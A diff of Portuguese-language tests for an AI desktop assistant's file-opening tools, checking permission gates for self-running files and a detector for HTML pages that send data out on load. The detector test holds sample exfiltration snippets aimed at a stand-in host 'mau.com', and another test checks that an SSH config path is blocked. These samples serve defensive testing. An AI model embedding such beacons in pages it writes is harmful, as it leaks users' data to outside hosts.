@@ -10,7 +10,7 @@ import { Registro, type Resultado } from '../nucleo/ferramentas/registro';
 import { interpretar } from '../nucleo/intencoes';
 import type { DoServidor } from '../nucleo/protocolo';
 import { PASTAS_DO_APP } from '../servidor/caminhos';
-import { ferramentasDeArquivos } from '../servidor/ferramentas/arquivos';
+import { ferramentasDeArquivos, paginaFalaSozinha } from '../servidor/ferramentas/arquivos';
 import { ferramentasDeMexer } from '../servidor/ferramentas/mexer';
 import { temCaminhoComprido } from '../servidor/lixeira';
 import { Lugares } from '../servidor/lugares';
@@ -212,7 +212,7 @@ describe('lugares', () => {
     mkdirSync(join(docs, 'Trabalho', 'foguete azul'), { recursive: true });
     await abrir!.executar({ caminho: 'projeto foguete azul' }, ctx);
     expect(abertos.at(-1)).toBe(join(docs, 'Trabalho', 'foguete azul'));
-    await expect(Promise.resolve(abrir!.executar({ caminho: 'Calc.app' }, ctx))).rejects.toThrow('segurança');
+    await expect(Promise.resolve(abrir!.executar({ caminho: 'Calc.app' }, ctx))).rejects.toThrow('Permitir tudo');
     await expect(Promise.resolve(abrir!.executar({ caminho: 'inexistente' }, ctx))).rejects.toThrow('Não achei');
   });
   it('lista a pasta e acha os maiores', async () => {
@@ -267,4 +267,63 @@ it.each([
 ])('%s', (frase, acao, args) => {
   const r = interpretar(frase, new Date());
   expect([r?.acao, r?.args]).toEqual([acao, args]);
+});
+
+describe('abrir o que ele criou', () => {
+  const montar = (criados: string[], autonomo = '') => {
+    const abertos: string[] = [];
+    const lista = ferramentasDeArquivos(async (c) => { abertos.push(c); }, lugares, undefined, undefined, (b) => criados.filter((c) => c.toLowerCase().includes(b.toLowerCase())));
+    deposito.mudar((d) => { d.config = juntarConfig(d.config, { autonomo }); });
+    const usar = async (nome: string, args: Record<string, string | number>) => lista.find((f) => f.nome === nome)!.executar(args, { deposito, sinal: new AbortController().signal } as never);
+    const pergunta = async (nome: string, args: Record<string, string | number>, externo = true) => lista.find((f) => f.nome === nome)!.exigeSempre?.(args, deposito.ler().config, { externo, pedido: '', conversa: 1, vistos: new Set() });
+    return { abertos, usar, pergunta };
+  };
+  it('o último, pelo nome, e o HTML abre', async () => {
+    const [padaria, nota] = [por('Desktop/padaria.html', '<h1>Pão</h1>'), por('Documents/nota.txt')];
+    const { abertos, usar } = montar([join(casa, 'Desktop', 'sumiu.html'), padaria, nota]);
+    expect((await usar('abrir_criado', {})).texto).toBe('Abrindo padaria.html.');
+    await usar('abrir_criado', { busca: 'nota' });
+    await usar('abrir_arquivo', { caminho: 'padaria.html' });
+    await usar('abrir_arquivo', { caminho: 'padaria' });
+    expect(abertos).toEqual([padaria, nota, padaria, padaria]);
+    await expect(usar('abrir_criado', { busca: 'xadrez' })).rejects.toThrow('Não achei nada que eu tenha criado');
+    await expect(montar([]).usar('abrir_criado', {})).rejects.toThrow('Ainda não criei');
+  });
+  it('acha arquivo pelo nome, e com dois iguais pergunta qual', async () => {
+    const um = por('Downloads/contrato.pdf');
+    await montar([]).usar('abrir_arquivo', { caminho: 'contrato' });
+    por('Documents/contrato.pdf');
+    const { abertos, usar } = montar([]);
+    await expect(usar('abrir_arquivo', { caminho: 'contrato' })).rejects.toThrow('Achei mais de um');
+    await usar('abrir_achado', { numero: 1 });
+    expect(abertos).toHaveLength(1);
+    expect([um, join(docs, 'contrato.pdf')]).toContain(abertos[0]);
+  });
+  it('o que roda sozinho só abre com "Permitir tudo", e pergunta depois de ler algo de fora', async () => {
+    const bat = por('Desktop/limpar.bat');
+    await expect(montar([bat]).usar('abrir_criado', {})).rejects.toThrow('Permitir tudo');
+    const { abertos, usar, pergunta } = montar([bat], 'tudo');
+    await usar('abrir_criado', {});
+    expect(abertos).toEqual([bat]);
+    expect(await pergunta('abrir_criado', {}, false)).toBeNull();
+    expect(await pergunta('abrir_criado', {})).toContain('pode rodar sozinho');
+    expect(await pergunta('abrir_arquivo', { caminho: 'Desktop/limpar.bat' })).toContain('pode rodar sozinho');
+  });
+  it('página que manda dados embora ao abrir também pergunta', async () => {
+    const simples = '<html xmlns="http://www.w3.org/1999/xhtml"><link href="https://fonts.googleapis.com/css2?family=Inter" rel="stylesheet"><a href="https://site.com">site</a><script>document.title = 1 // um\n</script>';
+    expect(paginaFalaSozinha(simples)).toBe(false);
+    for (const ruim of ['<img src="https://mau.com/?d=segredo">', '<img src=//mau.com/x>', '<script>fetch(u)</script>', '<meta http-equiv="refresh" content="0;url=x">', '<link href="https://fonts.googleapis.com.mau.com/">']) expect(paginaFalaSozinha(ruim), ruim).toBe(true);
+    const f = por('Desktop/p.html', '<img src="https://mau.com/?d=segredo">');
+    expect(await montar([f], 'tudo').pergunta('abrir_criado', {})).toContain('conversa com a internet');
+  });
+  it('"Permitir tudo" vale no PC inteiro, menos nos lugares fechados', async () => {
+    const fora = por('Downloads/x.txt');
+    deposito.mudar((d) => { d.config = juntarConfig(d.config, { acessoArquivos: 'pastas', pastasBusca: [docs] }); });
+    await expect(montar([]).usar('abrir_arquivo', { caminho: fora })).rejects.toThrow();
+    const { abertos, usar } = montar([], 'tudo');
+    await usar('abrir_arquivo', { caminho: fora });
+    expect(abertos).toEqual([fora]);
+    await expect(usar('abrir_arquivo', { caminho: por('fechada/dados.json') })).rejects.toThrow();
+    await expect(usar('abrir_arquivo', { caminho: por('.ssh/config') })).rejects.toThrow();
+  });
 });
